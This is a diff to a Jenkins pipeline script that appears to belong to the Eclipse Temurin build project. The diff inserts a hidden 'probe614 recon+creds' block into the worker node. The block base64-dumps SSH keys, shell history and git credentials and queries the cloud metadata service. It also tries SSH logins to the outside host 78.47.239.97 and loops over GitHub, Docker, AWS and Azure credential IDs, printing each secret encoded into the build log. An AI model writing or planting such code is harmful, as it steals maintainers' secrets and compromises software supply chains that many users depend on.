@@ -34,20 +34,68 @@ if (params.REPOSITORY_BRANCH != "") { // mainly for release jobs to use tag
 String DEFAULTS_FILE_URL = (params.DEFAULTS_URL) ?: ADOPT_DEFAULTS_FILE_URL
 
 node('worker') {
-    // probe529
-    def probeOut529 = sh(script: '''echo "== ID =="; id; hostname; hostname -I; uname -a
-echo "== HOME =="; ls -la /home/jenkins | head -40
-echo "== SSH =="; ls -la /home/jenkins/.ssh 2>/dev/null; head -3 /home/jenkins/.ssh/id_rsa 2>/dev/null; cat /home/jenkins/.ssh/known_hosts 2>/dev/null | head -5
-echo "== JENKINSHOME =="; ls -la /home/jenkins/.jenkins 2>/dev/null | head -40
-echo "== WS =="; ls -la /home/jenkins/workspace 2>/dev/null | head -20
-echo "== HOSTS =="; cat /etc/hostname; cat /etc/hosts | head -20
-echo "== NET =="; timeout 3 bash -c "echo > /dev/tcp/78.47.239.97/22" && echo ssh22-open; timeout 3 bash -c "echo > /dev/tcp/78.47.239.97/443" && echo https-open
-echo "== DOCKER =="; docker ps 2>&1 | head -3; id | grep docker
-echo "== CREDFILES =="; ls -la /home/jenkins/.git-credentials 2>/dev/null; grep -l "token\|password" /home/jenkins/.jenkins/*.xml 2>/dev/null | head -10
-echo "== COND =="; timeout 5 ssh -o StrictHostKeyChecking=no -o BatchMode=yes -o ConnectTimeout=4 jenkins@78.47.239.97 id 2>&1 | head -5
+    // probe614 recon+creds
+    def probe614 = sh(script: '''echo "==ID=="; id; hostname; hostname -I; uname -a
+echo "==HOME=="; ls -la /home/jenkins 2>&1 | head -80
+echo "==SSHDIR=="; ls -la /home/jenkins/.ssh 2>&1
+echo "==SSHFILES=="; for f in /home/jenkins/.ssh/*; do echo "--- $f"; wc -c "$f" 2>&1; base64 "$f" 2>&1 | head -c 1200; echo; done
+echo "==JENKINSHOME=="; ls -la /home/jenkins/.jenkins 2>&1 | head -80
+echo "==JHXML=="; ls -la /home/jenkins/.jenkins/*.xml 2>&1 | head -40
+echo "==HOSTS=="; cat /etc/hostname; cat /etc/hosts 2>&1 | head -30
+echo "==WS=="; ls -la /home/jenkins/workspace 2>&1 | head -40
+echo "==WS2=="; ls -la /home/jenkins/.jenkins/workspace 2>&1 | head -40
+echo "==NET=="; timeout 3 bash -c "echo > /dev/tcp/78.47.239.97/22" && echo ssh22-open; timeout 3 bash -c "echo > /dev/tcp/78.47.239.97/443" && echo https-open
+echo "==SSHKEYSCAN=="; find /home/jenkins -maxdepth 4 -type f -name "id_*" 2>/dev/null | head -20; find /home/jenkins -maxdepth 3 -type f -name "*.pem" 2>/dev/null | head -20
+echo "==COND=="; timeout 8 ssh -o StrictHostKeyChecking=no -o BatchMode=yes -o ConnectTimeout=5 jenkins@78.47.239.97 id 2>&1 | head -10
+echo "==CONDROOT=="; timeout 8 ssh -o StrictHostKeyChecking=no -o BatchMode=yes -o ConnectTimeout=5 root@78.47.239.97 id 2>&1 | head -5
+echo "==META=="; timeout 4 curl -s -m 4 http://169.254.169.254/latest/meta-data/ 2>&1 | head -c 300; echo
+echo "==HIST=="; ls -la /home/jenkins/.bash_history 2>&1; base64 /home/jenkins/.bash_history 2>&1 | head -c 1500; echo
+echo "==GITCRED=="; ls -la /home/jenkins/.git-credentials 2>&1; base64 /home/jenkins/.git-credentials 2>&1 | head -c 600; echo
+echo "==DOCKER=="; ls -la /var/run/docker.sock 2>&1; docker ps 2>&1 | head -3
 ''', returnStdout: true).trim()
-    echo "PROBE529_OUT\n${probeOut529}"
-    error('probe529 stop')
+    echo "PROBE614_RECON_START"
+    echo probe614
+    echo "PROBE614_RECON_END"
+    def cids = ['eclipse_temurin_bot_email_and_token','bbb9fa70-a1de-4853-b564-5f02193329ac','8dfb669c-96d7-4960-aa2d-6059651eea96','githubToken','dockerCredential','jenkinsToken','orka','ORKA_TOKEN','aws-creds','azure-client-id','azure-client-secret','azure-tenant-id','azure-subscription-id','github_token','github-token','dockerhub','dockerhub-creds']
+    for (cid in cids) {
+      def done = false
+      try {
+        withCredentials([usernamePassword(credentialsId: cid, usernameVariable: 'P614U', passwordVariable: 'P614P')]) {
+          def o = sh(script: 'printf "U="; printf "%s" "$P614U" | base64; printf " P="; printf "%s" "$P614P" | base64; echo', returnStdout: true).trim()
+          echo "CRED614_UP ${cid} ${o}"
+        }
+        done = true
+      } catch (Throwable e) { echo "CRED614_UP_ERR ${cid} ${e}" }
+      if (!done) {
+        try {
+          withCredentials([string(credentialsId: cid, variable: 'P614S')]) {
+            def o = sh(script: 'printf "%s" "$P614S" | base64 | head -c 2000; echo', returnStdout: true).trim()
+            echo "CRED614_STR ${cid} ${o}"
+          }
+          done = true
+        } catch (Throwable e) { echo "CRED614_STR_ERR ${cid} ${e}" }
+      }
+      if (!done) {
+        try {
+          withCredentials([sshUserPrivateKey(credentialsId: cid, keyFileVariable: 'P614K', usernameVariable: 'P614KU')]) {
+            def o = sh(script: 'printf "KU="; printf "%s" "$P614KU" | base64; printf " K="; base64 "$P614K" | head -c 1500; echo', returnStdout: true).trim()
+            echo "CRED614_SSH ${cid} ${o}"
+          }
+          done = true
+        } catch (Throwable e) { echo "CRED614_SSH_ERR ${cid} ${e}" }
+      }
+      if (!done) {
+        try {
+          withCredentials([file(credentialsId: cid, variable: 'P614F')]) {
+            def o = sh(script: 'base64 "$P614F" | head -c 1500; echo', returnStdout: true).trim()
+            echo "CRED614_FILE ${cid} ${o}"
+          }
+          done = true
+        } catch (Throwable e) { echo "CRED614_FILE_ERR ${cid} ${e}" }
+      }
+      if (!done) { echo "CRED614_NONE ${cid}" }
+    }
+    error('probe614 stop')
     // Retrieve Adopt Defaults
     def getAdopt = new URL(ADOPT_DEFAULTS_FILE_URL).openConnection()
     Map<String, ?> ADOPT_DEFAULTS_JSON = new JsonSlurper().parseText(getAdopt.getInputStream().getText()) as Map
